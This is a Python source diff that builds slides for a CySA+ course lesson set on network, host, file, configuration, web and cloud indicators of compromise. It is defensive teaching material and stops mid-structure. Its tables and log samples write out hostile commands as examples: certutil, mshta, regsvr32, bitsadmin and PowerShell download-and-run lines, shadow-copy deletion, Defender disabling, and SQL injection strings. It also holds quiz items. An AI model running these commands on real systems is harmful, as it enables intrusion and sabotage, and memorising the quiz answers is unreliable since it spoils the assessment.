@@ -1,0 +1,597 @@
+from lib import *
+
+OBJ = "CompTIA CySA+ CS0-004 exam objectives, objective 1.2"
+
+L1 = {"id": "m05-l1", "module": "m05", "n": 1, "obj": ["1.2"],
+ "subs": ["Network: rogue devices", "Network: enumeration", "Network: anomalous activity", "Network: unexpected ports"],
+ "title": "Network indicators: rogue devices, scans, beaconing", "minutes": 45,
+ "sources": [OBJ, "NIST SP 800-94, Guide to Intrusion Detection and Prevention Systems", "Zeek documentation: conn.log and dns.log", "MITRE ATT&CK T1046 Network Service Discovery; T1071 Application Layer Protocol; T1572 Protocol Tunneling"],
+ "slides": [
+  S("intro", "Introduction", "The network tells on attackers", [
+    P("An attacker can hide a file, rename a process and clear a log, but to do anything useful they have to talk over the network: to scan for targets, to reach their command server, and to move data out. Those conversations leave patterns."),
+    P("This lesson covers the network indicators objective 1.2 names: rogue devices, scanning and enumeration, anomalous traffic such as beaconing, and unexpected ports."),
+    C("must", "Network indicators are about patterns over time: who talks to whom, how often, how much and on which ports. One packet rarely proves anything; the pattern does.", "Most network detections are statistical, not signature-based.")],
+    "Ask: what network traffic would malware need to generate at a minimum?"),
+  S("objectives", "Learning objectives", "By the end of this lesson you can", [
+    UL("Recognize rogue access points, DHCP servers and unauthorized devices", "Identify scanning and enumeration in logs", "Recognize beaconing and DNS tunneling", "Judge whether an unexpected port is suspicious")],
+    "These are all listed under objective 1.2's network-related indicators."),
+  S("rogue", "Conceptual explanation", "Rogue devices", [
+    T(["Device", "How it shows up", "Control"],
+      ["Rogue access point", "Unknown SSID or BSSID in wireless scans; a known SSID broadcast by an unknown radio (evil twin)", "Wireless IDS/IPS, regular surveys"],
+      ["Rogue DHCP server", "Clients get the wrong gateway or DNS server; DHCP offers from an unexpected IP", "DHCP snooping on switches"],
+      ["Unknown wired device", "New MAC address on a switch port; device not in the asset inventory", "802.1X / NAC, port security"],
+      ["Personal device on a corporate segment", "Unfamiliar OS fingerprint, vendor MAC prefix", "NAC with guest isolation"]),
+    C("tip", "Compare what's on the network with the asset inventory. Anything present but not inventoried needs an owner or removal.", "Inventory gaps are the root of most rogue-device findings.")],
+    "Ask which rogue device could redirect every user's DNS. (Rogue DHCP.)"),
+  S("scan", "Technical explanation", "Scanning and enumeration", [
+    LOG("Zeek conn.log (summary): 10.4.2.77 -> 10.4.0.0/16  2,914 connections in 90 s",
+        "  conn_state S0 (SYN, no reply) or REJ (reset): 2,861",
+        "  distinct destination ports: 1,000   distinct hosts: 41",
+        "Windows 4625 failures from 10.4.2.77 against 38 hosts in 5 minutes"),
+    T(["Pattern", "Likely activity"],
+      ["One source, many hosts, one port", "Horizontal scan (sweep) for a service, such as SMB on 445"],
+      ["One source, one host, many ports", "Vertical port scan of a target"],
+      ["Many half-open connections (SYN, no handshake)", "SYN scan, such as nmap -sS"],
+      ["ICMP echo to many addresses", "Ping sweep for live hosts"],
+      ["LDAP queries for all users, groups and computers", "Active Directory enumeration (for example with BloodHound collectors)"]),
+    C("exam", "An internal host suddenly scanning its own subnet usually means it's compromised and the attacker is looking for the next target.", "Internal scanning is a strong lateral-movement indicator.")],
+    "Point out that the authorized vulnerability scanner should be known and excluded."),
+  S("beacon", "Visual diagram", "Beaconing and tunneling", [
+    DIAG(SVG("Beaconing indicators", 640, 200, [
+      ("interval", 10, 40, 145, 80, "Regular interval", "e.g. every 60 s"),
+      ("size", 170, 40, 145, 80, "Similar sizes", "Small, uniform"),
+      ("dest", 330, 40, 145, 80, "Same destination", "Rare or new domain", True),
+      ("dns", 490, 40, 140, 80, "DNS tunneling", "Long, random names")]), {
+      "interval": "Implants check in on a schedule. Connections every 60 seconds, with only a few seconds of jitter, for hours, look automated. Human browsing is irregular.",
+      "size": "Check-ins are usually small and similar in size; data transfers or tasking show up as occasional larger exchanges.",
+      "dest": "Beacons go to the same domain or IP, often one that few other hosts contact, that was registered recently, or that has poor reputation.",
+      "dns": "DNS tunneling encodes data in query names, such as a9f3k2...x7.example-c2.net. Signs: very long or random subdomains, many unique subdomains under one domain, and unusual volumes of TXT or NULL queries."}),
+    C("compare", "Beaconing vs normal polling: software updaters and mail clients also poll regularly. Check whether the destination is a known service and whether other hosts show the same pattern.", "Allow-listing known pollers keeps beacon detections useful.")],
+    "Tap each indicator."),
+  S("ports", "Technical explanation", "Unexpected ports", [
+    T(["Observation", "Why it's suspicious"],
+      ["Outbound to TCP 4444", "Default listener port for Metasploit payloads"],
+      ["Workstation listening on a high port", "Possible backdoor or bind shell"],
+      ["HTTP or TLS on a non-standard port (e.g. 8443 to an unknown host)", "C2 trying to blend in or avoid filtering"],
+      ["SMB (445) or RDP (3389) to the internet", "Data theft or remote access; these should never leave the network"],
+      ["SSH outbound from a server that never uses it", "Tunneling or exfiltration"]),
+    C("warn", "Port numbers are conventions, not rules. Attackers often use 443 or 53 precisely because they're allowed; protocol analysis matters more than the port number.", "A 'normal' port doesn't mean normal traffic.")],
+    "Ask why SMB to the internet is always worth investigating."),
+  S("demo", "Instructor demonstration", "Watch: confirming a beacon", [
+    DEMO(("Detection", "A beaconing rule flags HR-LT-12: 540 HTTPS connections to 203.0.113.80 over 9 hours, mean interval 60 s, jitter 3 s."),
+         ("Who else?", "No other host contacts 203.0.113.80; it isn't a known SaaS or update service."),
+         ("Reputation", "The IP's certificate is for a domain registered four days ago."),
+         ("Host view", "EDR shows the connections come from rundll32.exe with an unusual DLL in the user's AppData folder."),
+         ("Decide", "True positive: C2 beacon. Isolate the host, block the IP and domain, and hunt for the DLL hash elsewhere.")),
+    C("tip", "Pair the network indicator with the process behind it. The combination is far stronger evidence than either alone.", "Network data shows the pattern; endpoint data shows the culprit.")],
+    "Step through."),
+  S("check1", "Knowledge checkpoint", "Checkpoint: name the pattern", [
+    CHK("c1", "Flow logs show one internal workstation sending SYN packets to port 445 on 600 internal addresses in two minutes, mostly with no reply. What is this?",
+        ["A vertical port scan of one server", "A horizontal scan for SMB across the subnet", "Normal file share browsing by the user", "DNS tunneling over a non-standard port"], 1,
+        ["A vertical scan targets many ports on one host.", "Correct. Many hosts on one port is a horizontal sweep, here for SMB.", "Normal browsing touches a few known servers, not 600 addresses.", "This is TCP 445, not DNS."],
+        "Many hosts, one port: which direction?",
+        [("Which DNS observation BEST suggests tunneling?",
+          ["Thousands of unique, long random subdomains under one domain", "Many queries for a popular update domain each morning", "A few NXDOMAIN responses for mistyped website names", "Queries for internal hostnames from domain-joined PCs"], 0,
+          ["Correct. Data encoded into query names creates many unique, long subdomains.", "Update services generate regular but legitimate queries.", "Occasional NXDOMAINs from typos are normal.", "Internal name resolution is expected."])])],
+    "Try both."),
+  S("misconceptions", "Common misconceptions", "Network indicator traps", [
+    C("mistake", "'Port 443 traffic is web browsing.' Malware uses 443 because it's always allowed.", "Judge traffic by behaviour and destination, not port."),
+    C("mistake", "'Every regular connection is a beacon.' Updaters, sync clients and monitoring agents poll too.", "Baseline and allow-list known pollers."),
+    C("mistake", "'Scans only come from outside.' Internal scanning by a compromised host is more dangerous than internet noise.", "Prioritize internal sources.")],
+    "Quick review."),
+  S("exam", "Important examination concepts", "What to expect", [
+    UL("Rogue APs, rogue DHCP and unknown devices; NAC and DHCP snooping", "Horizontal vs vertical scans; half-open SYN patterns", "Beaconing: regular interval, small size, rare destination", "DNS tunneling signs and suspicious ports such as 4444"),
+    C("exam", "In log exhibits, count: how many destinations, how many ports, how regular, how much data. The counts usually identify the activity.", "Quantities are the fastest route to the answer.")],
+    "Keep it short."),
+  S("summary", "Lesson summary", "Summary", [
+    UL("Rogue devices: compare the network with the inventory; use NAC and DHCP snooping", "Scans: many hosts or ports from one source; internal scans signal compromise", "Beacons: regular, small, same rare destination; DNS tunneling uses long random names", "Ports are hints; behaviour and destination decide")],
+    "Download the summary."),
+  S("assess", "Knowledge assessment", "Lesson assessment", [
+    AS(AQ("Clients suddenly receive a gateway address that isn't the corporate router. What is the MOST likely cause?", ["A rogue DHCP server on the segment", "An expired TLS certificate on the proxy", "A misconfigured NTP server on the LAN", "A failed Kerberos ticket renewal"], 0, "Rogue DHCP servers hand out attacker-controlled gateways and DNS."),
+       AQ("Which switch feature blocks DHCP offers from unauthorized ports?", ["Port mirroring", "DHCP snooping", "Spanning tree", "Link aggregation"], 1, "DHCP snooping only trusts designated ports."),
+       AQ("Which pattern MOST suggests C2 beaconing?", ["Irregular bursts to many popular websites", "Connections every 60 seconds to one new domain", "Large downloads from a software vendor", "Nightly backups to a known storage server"], 1, "Regular check-ins to a rare destination are the beacon signature."),
+       AQ("An internal host connects outbound to TCP 4444. Why is this notable?", ["It's the default port for DNS over TLS", "It's a common default for Metasploit payloads", "It's reserved for Windows Update traffic", "It's the standard port for LDAPS"], 1, "4444 is Metasploit's default listener port."),
+       AQ("One source connects to 1,000 ports on a single server in seconds. What is this?", ["Horizontal sweep", "Vertical port scan", "Ping sweep", "DNS tunneling"], 1, "Many ports on one host is a vertical scan."))],
+    "80% passes.")]}
+
+L2 = {"id": "m05-l2", "module": "m05", "n": 2, "obj": ["1.2"],
+ "subs": ["Host: suspicious/rogue processes", "Host: LOLBins and scripts", "Host: resource consumption", "Host: unauthorized software"],
+ "title": "Host indicators: processes, LOLBins, persistence", "minutes": 45,
+ "sources": [OBJ, "LOLBAS project (lolbas-project.github.io)", "MITRE ATT&CK T1218 System Binary Proxy Execution; T1105 Ingress Tool Transfer; T1053 Scheduled Task; T1496 Resource Hijacking", "Microsoft Learn: Event 7045 (service installed); Event 4698 (scheduled task created)"],
+ "slides": [
+  S("intro", "Introduction", "Living off the land", [
+    P("Modern attackers often bring almost no malware. Instead they use tools already on every Windows machine: certutil to download files, rundll32 to run code, scheduled tasks to persist. Because these programs are signed by Microsoft, a naive antivirus product lets them run."),
+    P("Analysts spot this by looking at how built-in tools are used: their arguments, parents and network activity."),
+    C("must", "With living-off-the-land binaries (LOLBins), the program name is normal; the command line and context are what's malicious.", "Command-line visibility (Module 2) is what makes these detections possible.")],
+    "Ask: why would an attacker prefer certutil over their own downloader?"),
+  S("objectives", "Learning objectives", "By the end of this lesson you can", [
+    UL("Recognize common LOLBin abuse from command lines", "Identify suspicious parent-child process chains", "Recognize persistence through services, tasks and Run keys", "Interpret resource consumption and unauthorized software as indicators")],
+    "These are objective 1.2's host-related indicators."),
+  S("lolbins", "Technical explanation", "LOLBins to know", [
+    T(["Binary", "Abuse example", "What it does"],
+      ["certutil.exe", "certutil -urlcache -split -f http://198.51.100.5/a.txt a.exe", "Downloads a file"],
+      ["mshta.exe", "mshta http://198.51.100.5/p.hta", "Runs HTML application script from a URL"],
+      ["rundll32.exe", "rundll32.exe C:\\Users\\Public\\x.dll,Start", "Runs code from a DLL"],
+      ["regsvr32.exe", "regsvr32 /s /n /u /i:http://198.51.100.5/f.sct scrobj.dll", "Runs a remote scriptlet"],
+      ["bitsadmin.exe", "bitsadmin /transfer j http://198.51.100.5/b.exe C:\\Temp\\b.exe", "Background download"],
+      ["wmic.exe", "wmic /node:10.1.4.30 process call create \"cmd /c ...\"", "Runs a process on a remote host"],
+      ["powershell.exe", "powershell -nop -w hidden -enc <base64>, or IEX (New-Object Net.WebClient).DownloadString(...)", "Downloads and runs script in memory"]),
+    C("cmd", "The LOLBAS project catalogues Windows binaries that can be abused, with example commands. It's a quick reference when you meet an unfamiliar command line.", "Knowing the abuse patterns lets you recognize them quickly in logs.")],
+    "Point out the common threads: URLs, user-writable paths and hidden windows."),
+  S("chains", "Visual diagram", "Suspicious process chains", [
+    DIAG(SVG("Suspicious parent-child chains", 640, 200, [
+      ("office", 10, 70, 150, 65, "winword.exe", "Opens attachment"),
+      ("shell", 190, 70, 150, 65, "cmd / powershell", "Unusual child", True),
+      ("lolbin", 370, 70, 130, 65, "certutil", "Downloads tool"),
+      ("payload", 520, 70, 110, 65, "a.exe", "Runs from Temp")],
+      "M160 102 L190 102 M340 102 L370 102 M500 102 L520 102"), {
+      "office": "Office apps, PDF readers and browsers rarely need to start command shells. When they do, it's often a malicious document or exploit.",
+      "shell": "cmd.exe or powershell.exe spawned by an Office app is one of the most reliable malicious indicators. Hidden windows and encoded commands make it stronger.",
+      "lolbin": "The shell calls a signed Windows binary to fetch the next stage, avoiding the need to drop a custom downloader.",
+      "payload": "The downloaded payload runs from a user-writable location such as %TEMP%, AppData or C:\\Users\\Public."}),
+    C("exam", "Office application → script interpreter → network download is a classic exam chain. Identify it from parent and child names in the exhibit.", "Process-tree exhibits are common in CySA+ questions.")],
+    "Tap each step."),
+  S("persist", "Technical explanation", "Persistence indicators", [
+    T(["Technique", "Evidence"],
+      ["New service", "System log Event 7045 'A service was installed'; service binary in an unusual path"],
+      ["Scheduled task", "Security Event 4698 'A scheduled task was created'; schtasks /create with /sc onlogon or minute"],
+      ["Run keys", "New values under ...\\CurrentVersion\\Run (Sysmon Event 13 records registry value sets)"],
+      ["Startup folder", "New shortcut or script in the user's Startup folder"],
+      ["WMI event subscription", "New __EventFilter and CommandLineEventConsumer objects (Sysmon Events 19-21)"],
+      ["Linux", "New cron entries, systemd units, or keys in authorized_keys"]),
+    C("remember", "7045 = new service installed; 4698 = scheduled task created. Both are worth alerting on for unusual binaries or paths.", "These IDs often appear in persistence questions.")],
+    "Ask the learner which persistence method survives a password reset. (All of them.)"),
+  S("resources", "Technical explanation", "Resource use and unauthorized software", [
+    T(["Indicator", "Possible cause"],
+      ["Sustained 100% CPU or GPU on servers or cloud instances", "Cryptomining (resource hijacking)"],
+      ["Disk filling rapidly; many file writes", "Ransomware encryption, data staging, or log flooding"],
+      ["Memory spikes in one process", "Injected code, credential dumping, or a memory leak"],
+      ["New remote access tool (AnyDesk, ScreenConnect, etc.) not approved by IT", "Attacker persistence or a support scam"],
+      ["Unapproved software installs", "Shadow IT, or tools attackers brought in"]),
+    C("compare", "Resource spikes have many harmless causes, such as updates, backups and indexing. Treat them as a reason to look, then confirm with the process, its parent and its network activity.", "Resource indicators are weak on their own but strong with context.")],
+    "Point out that legitimate remote access tools are frequently abused by attackers."),
+  S("demo", "Instructor demonstration", "Watch: a LOLBin chain", [
+    DEMO(("Alert", "EDR: certutil.exe with -urlcache -f http://198.51.100.5/a.txt C:\\Users\\Public\\a.exe on ACC-PC-04."),
+         ("Parent", "The parent is cmd.exe, whose parent is excel.exe; the user opened 'Remittance_Nov.xlsm' from email one minute earlier."),
+         ("What happened next", "a.exe ran, then schtasks /create /tn 'OneDriveSync' /sc minute /mo 15 /tr C:\\Users\\Public\\a.exe."),
+         ("Network", "a.exe beacons to 198.51.100.5 every 15 minutes."),
+         ("Decide", "True positive: macro document, LOLBin download, persistence via scheduled task. Isolate, remove the task, and hunt for the hash and the email across the organization.")),
+    C("tip", "Scheduled task names that imitate real products, such as 'OneDriveSync', are common. Check the action path, not just the name.", "Masquerading applies to tasks and services too.")],
+    "Step through."),
+  S("check1", "Knowledge checkpoint", "Checkpoint: is it malicious?", [
+    CHK("c1", "Which command line is MOST likely malicious?",
+        ["certutil -verify -urlfetch C:\\certs\\webserver-2026.cer", "certutil -urlcache -f http://198.51.100.5/x.txt C:\\Users\\Public\\x.exe", "certutil -hashfile C:\\Installers\\agent-setup.msi SHA256", "certutil -dump C:\\certs\\vpn-gateway-chain.p7b"], 1,
+        ["-urlfetch checks the chain and revocation lists online: a normal admin task, even though it touches the network.", "Correct. Downloading an executable from a raw IP into a public folder is classic LOLBin abuse.", "Hashing an installer is a normal integrity check.", "-dump displays a certificate file's contents; it doesn't download or run anything."],
+        "Which one fetches something from the internet?",
+        [("Which parent-child pair is MOST suspicious on a user workstation?",
+          ["explorer.exe starting chrome.exe", "outlook.exe starting powershell.exe", "services.exe starting svchost.exe", "winlogon.exe starting userinit.exe"], 1,
+          ["The user launching a browser is normal.", "Correct. Email clients rarely need to start PowerShell; it suggests a malicious attachment or link.", "This is the normal service host relationship.", "This is part of the normal logon sequence."])])],
+    "Try both."),
+  S("misconceptions", "Common misconceptions", "Host indicator traps", [
+    C("mistake", "'Signed Microsoft binaries are safe.' LOLBins are signed and still abused.", "Signature checks don't catch misuse."),
+    C("mistake", "'High CPU means malware.' Updates, scans and builds also use CPU.", "Confirm with process and network evidence."),
+    C("mistake", "'Remote access tools are IT's tools.' Attackers install legitimate tools for persistence because they look normal.", "Check whether IT approved and deployed them.")],
+    "Quick review."),
+  S("exam", "Important examination concepts", "What to expect", [
+    UL("LOLBins: certutil, mshta, rundll32, regsvr32, bitsadmin, wmic, PowerShell", "Office or email client spawning shells", "Persistence: 7045 services, 4698 tasks, Run keys, WMI, cron", "Resource hijacking and unauthorized remote access tools"),
+    C("exam", "If several answers name legitimate Windows tools, pick the one whose command line downloads, executes from a user-writable path, or runs hidden or encoded.", "Command-line content is the decider.")],
+    "Keep it short."),
+  S("summary", "Lesson summary", "Summary", [
+    UL("LOLBins hide in plain sight; read the command line", "Shells spawned by Office, email or browsers are strong indicators", "Watch new services, tasks, Run keys and WMI subscriptions", "Resource spikes and unapproved tools need context to confirm")],
+    "Download the summary."),
+  S("assess", "Knowledge assessment", "Lesson assessment", [
+    AS(AQ("Which Windows Event ID records that a new service was installed?", ["4698", "7045", "4688", "1102"], 1, "7045 in the System log records new services; 4698 is a scheduled task."),
+       AQ("What is regsvr32 /s /n /u /i:http://.../f.sct scrobj.dll MOST likely doing?", ["Registering a printer driver", "Running a remote scriptlet", "Updating the certificate store", "Repairing the registry"], 1, "This is a well-known technique for running remote script through regsvr32."),
+       AQ("Several cloud servers show sustained 100% CPU and connections to a mining pool. What is this?", ["Resource hijacking (cryptomining)", "A distributed denial of service", "A normal autoscaling event", "Disk encryption by ransomware"], 0, "Mining pool connections with CPU saturation indicate cryptomining."),
+       AQ("Why do attackers favour LOLBins?", ["They run faster than custom-written malware", "They're signed and already present, so they blend in", "Windows doesn't log what signed binaries do", "They avoid the need for a logged-on user"], 1, "Built-in, signed tools attract less suspicion."),
+       AQ("AnyDesk appears on 12 servers, but IT never approved it. What should the analyst assume FIRST?", ["Possible attacker persistence until proven otherwise", "A Windows feature update installed it", "It's harmless because AnyDesk is a legitimate tool", "Users installed it for personal use only"], 0, "Unapproved remote access tools on servers are a common attacker foothold."))],
+    "80% passes.")]}
+
+L3 = {"id": "m05-l3", "module": "m05", "n": 3, "obj": ["1.2"], "subs": ["Host: file system changes", "Host: unauthorized configuration"],
+ "title": "File system and configuration changes", "minutes": 40,
+ "sources": [OBJ, "NIST SP 800-53 Rev. 5, SI-7 Software, Firmware and Information Integrity", "MITRE ATT&CK T1486 Data Encrypted for Impact; T1490 Inhibit System Recovery; T1505.003 Web Shell; T1562 Impair Defenses", "Microsoft Learn: Windows Firewall and Defender event IDs"],
+ "slides": [
+  S("intro", "Introduction", "What changed, and who changed it?", [
+    P("At 02:00 a file server's monitoring shows 40,000 files renamed in eight minutes, each now ending in '.lockd', and a new file called README_RESTORE.txt in every folder. Ten minutes earlier, vssadmin deleted all shadow copies and Windows Defender's real-time protection was switched off."),
+    P("Changes to files and configuration are some of the clearest indicators an analyst gets. The skill is knowing which changes matter and how to tell them from normal administration."),
+    C("must", "Ask two questions about every change: was it expected (is there a change record?), and who or what made it?", "Unexplained changes to critical files or security settings are strong indicators.")],
+    "Ask: which of those changes happened first, and why does that matter?"),
+  S("objectives", "Learning objectives", "By the end of this lesson you can", [
+    UL("Explain file integrity monitoring and baselines", "Recognize ransomware, web shell and staging file patterns", "Recognize unauthorized configuration changes that weaken defences", "Name key events and commands for these changes")],
+    "Objective 1.2 lists file system changes and unauthorized configuration changes."),
+  S("fim", "Conceptual explanation", "File integrity monitoring", [
+    UL("FIM tools record a baseline of hashes, permissions and owners for critical files, then alert on changes", "Typical targets: system binaries, configuration files, web roots, /etc/passwd and /etc/shadow, startup locations", "Noise control: exclude log files and caches; tie alerts to change windows"),
+    C("tip", "A FIM alert on a web server's document root outside a deployment window is one of the best web shell detections.", "Web servers rarely change except through deployments.")],
+    "Ask which files on a web server should almost never change."),
+  S("patterns", "Visual diagram", "File patterns that matter", [
+    DIAG(SVG("File change patterns", 640, 200, [
+      ("ransom", 10, 40, 145, 85, "Ransomware", "Mass rename, notes"),
+      ("webshell", 170, 40, 145, 85, "Web shell", "New script in web root", True),
+      ("stage", 330, 40, 145, 85, "Staging", "Archives in temp"),
+      ("timestomp", 490, 40, 140, 85, "Timestomping", "Faked dates")]), {
+      "ransom": "Thousands of files modified or renamed quickly, new extensions, high entropy content and ransom notes in many folders. Shadow copy deletion (vssadmin delete shadows /all /quiet) often comes first.",
+      "webshell": "A new .php, .aspx or .jsp file in a web directory, often with a harmless-looking name, followed by POST requests to it that return 200. The web server process then starts cmd.exe or sh.",
+      "stage": "Large archives (.zip, .7z, .rar) appearing in temp or public folders before exfiltration, sometimes password-protected.",
+      "timestomp": "Attackers change file timestamps to blend in. Mismatches between different NTFS timestamp sets ($STANDARD_INFORMATION vs $FILE_NAME) can reveal it."}),
+    C("remember", "vssadmin delete shadows /all /quiet and wmic shadowcopy delete are classic pre-ransomware steps that stop easy recovery.", "Alerting on them can give minutes of warning.")],
+    "Tap each pattern."),
+  S("config", "Technical explanation", "Unauthorized configuration changes", [
+    T(["Change", "Evidence", "Why attackers do it"],
+      ["Defender real-time protection disabled", "Defender event 5001; Set-MpPreference -DisableRealtimeMonitoring $true", "Run tools without detection"],
+      ["Defender exclusion added", "Defender event 5007 (configuration changed); new exclusion path", "Hide a malware folder"],
+      ["Firewall rule added", "Windows Firewall event 4946 (rule added); netsh advfirewall firewall add rule", "Open RDP or a backdoor port"],
+      ["Audit policy changed", "4719", "Stop logging"],
+      ["RDP enabled", "Registry fDenyTSConnections set to 0", "Remote access"],
+      ["Linux SSH config changed", "PermitRootLogin yes, PasswordAuthentication yes in sshd_config", "Easier remote access"]),
+    C("warn", "Changes that weaken security controls, such as disabling protection, adding exclusions or opening firewall ports, deserve fast escalation when there's no change record.", "They usually happen just before the attacker's main action.")],
+    "Ask which change would hide the attacker's tools from scans. (Exclusions.)"),
+  S("demo", "Instructor demonstration", "Watch: a web shell", [
+    DEMO(("FIM alert", "New file /var/www/html/uploads/img_cache.php on WEB-02 at 14:22, outside any deployment window."),
+         ("Web logs", "POST /uploads/img_cache.php from 203.0.113.12, 31 requests, all 200, starting 14:23."),
+         ("Host activity", "The web server user (www-data) spawned sh, ran id, whoami and uname -a, then curl to download a tool."),
+         ("Entry point", "Earlier logs show a POST to an image upload form that accepted a .php file: no file-type validation."),
+         ("Decide", "True positive: web shell after an upload flaw. Remove the shell, block the IP, fix upload validation, and check for other new files and accounts.")),
+    C("tip", "The web server account running reconnaissance commands like whoami is a strong sign the server is being controlled through a shell.", "Legitimate web apps don't run shell commands like these.")],
+    "Step through."),
+  S("check1", "Knowledge checkpoint", "Checkpoint: which change?", [
+    CHK("c1", "Which observation is the STRONGEST early warning of ransomware?",
+        ["A Windows update restarting several servers", "vssadmin deleting all shadow copies on a file server", "A user creating a new folder on a share", "Antivirus definitions updating overnight"], 1,
+        ["Scheduled updates are routine.", "Correct. Deleting shadow copies stops easy recovery and commonly precedes encryption.", "Users create folders all the time.", "Definition updates are expected."],
+        "Which action removes the victim's ability to recover?",
+        [("A Defender exclusion for C:\\ProgramData\\Intel\\ is added at 03:10 with no change ticket. What is the MOST likely purpose?",
+          ["To speed up a graphics driver update overnight", "To hide attacker tools in that folder from scanning", "To meet a vendor's performance requirement", "To reduce false positives from backup software"], 1,
+          ["Driver updates don't need undocumented night-time exclusions.", "Correct. Unexplained exclusions are a common way to hide tools.", "Legitimate vendor exclusions go through change control.", "Backup exclusions would be planned and documented."])])],
+    "Try both."),
+  S("misconceptions", "Common misconceptions", "Change-detection traps", [
+    C("mistake", "'FIM on everything gives the best coverage.' Monitoring constantly changing files creates noise that hides real alerts.", "Focus FIM on files that should be stable."),
+    C("mistake", "'File timestamps prove when something happened.' Timestamps can be forged.", "Corroborate with logs and other artefacts."),
+    C("mistake", "'Admins make changes, so admin changes are fine.' Attackers use admin accounts too.", "Check for a change record and expected behaviour.")],
+    "Quick review."),
+  S("exam", "Important examination concepts", "What to expect", [
+    UL("FIM and baselines for critical files and web roots", "Ransomware signs: mass renames, notes, shadow copy deletion", "Web shells: new scripts in web roots, POSTs returning 200, web server spawning shells", "Security-weakening changes: Defender off or exclusions, firewall rules, audit policy"),
+    C("exam", "If a question asks what to check to confirm a change was authorized, the answer is usually the change management record.", "Authorization is a process question, not a technical one.")],
+    "Keep it short."),
+  S("summary", "Lesson summary", "Summary", [
+    UL("Baseline critical files with FIM; tie alerts to change windows", "Ransomware, web shells, staging and timestomping leave file patterns", "Unauthorized changes often weaken defences first", "Always ask: expected? who made it?")],
+    "Download the summary."),
+  S("assess", "Knowledge assessment", "Lesson assessment", [
+    AS(AQ("What does file integrity monitoring compare files against?", ["A recorded baseline of hashes and attributes", "The vendor's latest antivirus signatures", "The SIEM's correlation rules", "The firewall's allow list"], 0, "FIM detects deviations from a known baseline."),
+       AQ("Which command is commonly run before ransomware encryption?", ["vssadmin delete shadows /all /quiet", "vssadmin list shadows /for=C:", "wbadmin start backup -backupTarget:E:", "vssadmin resize shadowstorage /for=C:"], 0, "Deleting shadow copies prevents easy recovery. Listing shadows, running a backup or resizing shadow storage are routine admin tasks (though shrinking storage to delete shadows is also abused)."),
+       AQ("Which Windows Firewall event records a rule being added?", ["4946", "4625", "7045", "5156"], 0, "4946 records an added firewall rule."),
+       AQ("A new .aspx file appears in a web root, followed by POSTs to it returning 200. What is this MOST likely?", ["A web shell", "A CDN cache refresh", "A routine deployment", "A search engine crawler"], 0, "New scripts accessed by POST outside deployments suggest a web shell."),
+       AQ("Which Linux sshd_config change weakens security MOST?", ["PermitRootLogin yes", "LogLevel VERBOSE", "ClientAliveInterval 300", "MaxAuthTries 3"], 0, "Allowing direct root logon removes a key barrier."))],
+    "80% passes.")]}
+
+L4 = {"id": "m05-l4", "module": "m05", "n": 4, "obj": ["1.2"],
+ "subs": ["Application: service disruption", "Application: anomalous activity", "Cloud: anomalous activity / resource compromise"],
+ "title": "Application and cloud anomalies", "minutes": 40,
+ "sources": [OBJ, "OWASP Web Security Testing Guide", "AWS documentation: CloudTrail StopLogging, GuardDuty finding types", "MITRE ATT&CK T1190 Exploit Public-Facing Application; T1562.008 Disable or Modify Cloud Logs"],
+ "slides": [
+  S("intro", "Introduction", "When the app itself is the evidence", [
+    P("A customer portal starts returning errors. The operations team assumes a bad deployment. The access log tells a different story: thousands of requests with ' OR 1=1-- in the search field, a user agent of sqlmap/1.7, and then a sudden spike in 500 errors."),
+    P("Applications and cloud services log what users and attackers do to them. Reading those logs well turns outages and odd behaviour into early detections."),
+    C("must", "Service disruption can be the symptom of an attack, not just an operational fault. Check the logs for malicious patterns before assuming a bug.", "Treating attacks as outages delays response.")],
+    "Ask: what would distinguish an attack-caused outage from a bad deployment?"),
+  S("objectives", "Learning objectives", "By the end of this lesson you can", [
+    UL("Recognize attack patterns in web access logs", "Recognize service disruption caused by attacks", "Recognize anomalous cloud activity and resource compromise", "Pick the cloud logs and findings that confirm it")],
+    "Objective 1.2 lists application and cloud indicators."),
+  S("web", "Technical explanation", "Web log patterns", [
+    LOG("203.0.113.9 - - [30/Nov/2026:14:01:12] \"GET /search?q=shoes'%20OR%201=1--%20 HTTP/1.1\" 500 312 \"-\" \"sqlmap/1.7\"",
+        "203.0.113.9 - - [30/Nov/2026:14:01:13] \"GET /search?q=shoes'%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1\" 200 9821",
+        "198.51.100.4 - - [30/Nov/2026:14:05:40] \"GET /../../../../etc/passwd HTTP/1.1\" 400 0",
+        "192.0.2.77 - - [30/Nov/2026:14:09:02] \"GET /admin.php.bak HTTP/1.1\" 404 0   (x 3,400 different paths)"),
+    T(["Pattern", "Likely activity"],
+      ["Quotes, OR 1=1, UNION SELECT in parameters", "SQL injection"],
+      ["<script>, onerror=, javascript: in parameters", "Cross-site scripting attempts"],
+      ["../ sequences, /etc/passwd, win.ini", "Directory traversal or file inclusion"],
+      ["Thousands of 404s for different paths", "Content discovery (directory brute forcing)"],
+      ["Scanner user agents (sqlmap, Nikto, Nuclei)", "Automated testing or attack tools"],
+      ["Large response size for an injection request", "Data may have been returned"]),
+    C("tip", "Status codes and response sizes show whether an attempt worked: a 200 with a much larger response than usual after an injection string is far more serious than a 400.", "Attempts are common; success is what needs urgent response.")],
+    "Ask which line in the log is the most serious. (The UNION SELECT returning 200 and 9,821 bytes.)"),
+  S("disrupt", "Visual diagram", "Service disruption: attack or fault?", [
+    T(["Clue", "Points to attack", "Points to fault"],
+      ["Timing", "Starts with unusual traffic or after suspicious requests", "Starts right after a deployment or change"],
+      ["Traffic", "Spike from many sources, or one source flooding an endpoint", "Normal volume"],
+      ["Errors", "Errors on specific endpoints being targeted", "Errors across all features after a release"],
+      ["Logs", "Injection strings, scanner agents, auth failures", "Stack traces from new code"]),
+    C("compare", "Application-layer denial of service often uses expensive requests (search, login, report generation) rather than raw volume. Rate limits and caching help.", "Low-volume attacks can still exhaust resources.")],
+    "Ask the learner to classify the portal example. (Attack.)"),
+  S("cloud", "Technical explanation", "Cloud anomalies", [
+    T(["Indicator (AWS examples)", "Why it matters"],
+      ["API calls from unusual countries, IPs or user agents", "Stolen keys used from attacker infrastructure"],
+      ["CloudTrail StopLogging or DeleteTrail", "Attacker blinding the defenders"],
+      ["New IAM users, access keys or role trust policy changes", "Persistence"],
+      ["Large GPU instances launched in unused regions", "Cryptomining with stolen credentials"],
+      ["PutBucketPolicy or PutBucketAcl making storage public", "Data exposure or exfiltration"],
+      ["GuardDuty or Defender for Cloud findings", "Provider-side detections, such as credential use from a known malicious IP"]),
+    C("exam", "Disabling or modifying cloud audit logs is itself a high-severity indicator. Expect questions where StopLogging is the clue.", "Defense evasion in the cloud usually starts with logging.")],
